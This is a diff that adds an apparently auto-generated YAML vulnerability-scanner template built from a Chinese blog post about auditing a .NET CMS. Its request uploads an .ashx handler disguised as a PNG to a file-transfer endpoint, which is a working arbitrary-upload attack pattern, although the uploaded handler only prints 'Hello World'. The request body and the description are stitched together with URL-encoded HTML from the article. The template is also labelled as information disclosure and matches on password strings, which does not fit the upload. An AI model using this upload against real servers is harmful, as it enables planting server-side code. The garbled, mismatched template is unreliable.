@@ -1,0 +1,106 @@
+Id:
+VulnIde: 'vuln-Tss-4011'
+Name: 'web安全孙子的笨比.net审计过程'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/Handler/FileTransferHandler.ashx?Action=ClipUpload'
+    Headers: |-
+      Accept: application/json, text/javascript, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundarySBJd6SVtIrIWGGP5
+      Cookie: ASP.NET_SessionId=lap5sx00tc4deuoq2jul1fbv; Language=zh-CN
+    PostData: |-
+      ------WebKitFormBoundarySBJd6SVtIrIWGGP5
+      Content-Disposition: form-data; name="files[]"; filename="456.ashx"
+      Content-Type: image/png
+      <%@ Language="C#" Class="Handler1" %>
+      public class Handler1 : System.Web.IHttpHandler,System.Web.SessionState.IRequiresSessionState
+      {
+      public void ProcessRequest(System.Web.HttpContext Context)
+      {
+      Context.Response.ContentType = "text/plain";
+      Context.Response.Write("Hello World");
+      }
+      public bool IsReusable
+      {
+      get
+      {
+      return false;
+      }
+      }
+      }
+      ------WebKitFormBoundarySBJd6SVtIrIWGGP5--%3C/pre%3E%3Cp data-lake-id="udd6d93d9" id="udd6d93d9"%3E
+      %3Cimg src="/ueditor/php/upload/image/20231230/1703937606516785.png" title="web安全孙子的笨比.net审计过程" alt="1684920588895-7ac7f5d9-e940-4ab7-8e09-b93d68dd6848.png"%3E%3C/img%3E
+      %3C/p%3E%3Cp data-lake-id="ue4b86a0c" id="ue4b86a0c"%3E%3Cbr%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E然后访问: http://test.com/Resources/image/33246xxxxxxxxxxxxx3374a.ashx
+      查看效果%3C/pre%3E%3Cp data-lake-id="ub7fdb6c4" id="ub7fdb6c4"%3E
+      %3Cimg src="/ueditor/php/upload/image/20231230/1703937607865378.png" title="web安全孙子的笨比.net审计过程" alt="1649988405734-9ae7439c-5b1a-40b1-b151-ab6d6cc4c246.png"%3E%3C/img%3E
+      %3C/p%3E%3Ch1 data-lake-id="ZPTjJ" id="ZPTjJ"%3E%3Cspan data-lake-id="u3d46daaa" id="u3d46daaa"%3E0x06 总结%3C/span%3E%3C/h1%3E%3Cp data-lake-id="u611e75b6" id="u611e75b6"%3E%3Cspan data-lake-id="u4983c31b" id="u4983c31b"%3E总的来说,.net的代码都比较的清晰明了,有点编程基础的话哪怕没正式学过.net也可以通过变量名,方法名,很快很好的审计出漏洞,对比其它语言例如java简单太多了%3C/span%3E%3C/p%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】web安全孙子的笨比.net审计过程
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="90b86c5c" id="90b86c5c"%3E%3Cspan data-lake-id="ub58ae5f2" id="ub58ae5f2"%3E0x01 前言%3C/span%3E%3C/h1%3E%3Cp data-lake-id="u29c99b91" id="u29c99b91"%3E%3Cspan data-lake-id="u2717c70c" id="u2717c70c"%3E最近在打项目的时候,站点日常日不下来,于是只能打打供应商迂回一下来进行渗透了%3C/span%3E%3C/p%3E%3Cp data-lake-id="u1a6c3639" id="u1a6c3639"%3E%3Cspan data-lake-id="uc80f4f3b" id="uc80f4f3b"%3E刚好又发现了一些CMS,又刚好搞到了源码,接着又刚好感觉自己好像没有从来审过.net的源码%3C/span%3E%3C/p%3E%3Cp data-lake-id="uf58fbffc" id="uf58fbffc"%3E%3Cspan data-lake-id="ue536ba71" id="ue536ba71"%3E自己也没有发过.new审计的文章,于是就写写顺便给自己入入门咯%3C/span%3E%3C/p%3E%3Ch1 data-lake-id="mKgRc" id="mKgRc"%3E%3Cspan data-lake-id="u17280d5e" id="u17280d5e"%3E0x02 技能要求%3C/span%3E%3C/h1%3E%3Cp data-lake-id="uf07a7f5d" id="uf07a7f5d"%3E%3Cspan data-lake-id="ueb3411ac" id="ueb3411ac"%3E这一点很重要, 决定了能不能看懂这一篇简单的文章%3C/span%3E%3C/p%3E%3Col list="ub4f7e521"%3E%3Cli fid="u97236da9" data-lake-id="u8a00c179" id="u8a00c179"%3E%3Cspan data-lake-id="ubc07f79a" id="ubc07f79a"%3E提前准备一个,下雨知道躲雨,不会乱捡地上的东西吃,大小便知道自理,会玩智能手机的大脑 %3C/span%3E%3C/li%3E
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-2187）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102187
+  https://github.com/dnSpy/dnSpy
+  https://github.com/dnSpy/dnSpy%3C/span%3E%3C/a%3E%3C/p%3E%3Cp
+  https://github.com/dnSpy/dnSpy/releases/download/v6.1.8/dnSpy-net-win64.zip
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: web安全孙子的笨比.net审计过程
+    Description: |
+      【语料描述】web安全孙子的笨比.net审计过程
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="90b86c5c" id="90b86c5c"%3E%3Cspan data-lake-id="ub58ae5f2" id="ub58ae5f2"%3E0x01 前言%3C/span%3E%3C/h1%3E%3Cp data-lake-id="u29c99b91" id="u29c99b91"%3E%3Cspan data-lake-id="u2717c70c" id="u2717c70c"%3E最近在打项目的时候,站点日常日不下来,于是只能打打供应商迂回一下来进行渗透了%3C/span%3E%3C/p%3E%3Cp data-lake-id="u1a6c3639" id="u1a6c3639"%3E%3Cspan data-lake-id="uc80f4f3b" id="uc80f4f3b"%3E刚好又发现了一些CMS,又刚好搞到了源码,接着又刚好感觉自己好像没有从来审过.net的源码%3C/span%3E%3C/p%3E%3Cp data-lake-id="uf58fbffc" id="uf58fbffc"%3E%3Cspan data-lake-id="ue536ba71" id="ue536ba71"%3E自己也没有发过.new审计的文章,于是就写写顺便给自己入入门咯%3C/span%3E%3C/p%3E%3Ch1 data-lake-id="mKgRc" id="mKgRc"%3E%3Cspan data-lake-id="u17280d5e" id="u17280d5e"%3E0x02 技能要求%3C/span%3E%3C/h1%3E%3Cp data-lake-id="uf07a7f5d" id="uf07a7f5d"%3E%3Cspan data-lake-id="ueb3411ac" id="ueb3411ac"%3E这一点很重要, 决定了能不能看懂这一篇简单的文章%3C/span%3E%3C/p%3E%3Col list="ub4f7e521"%3E%3Cli fid="u97236da9" data-lake-id="u8a00c179" id="u8a00c179"%3E%3Cspan data-lake-id="ubc07f79a" id="ubc07f79a"%3E提前准备一个,下雨知道躲雨,不会乱捡地上的东西吃,大小便知道自理,会玩智能手机的大脑 %3C/span%3E%3C/li%3E
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-2187）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-2187)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-2187). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
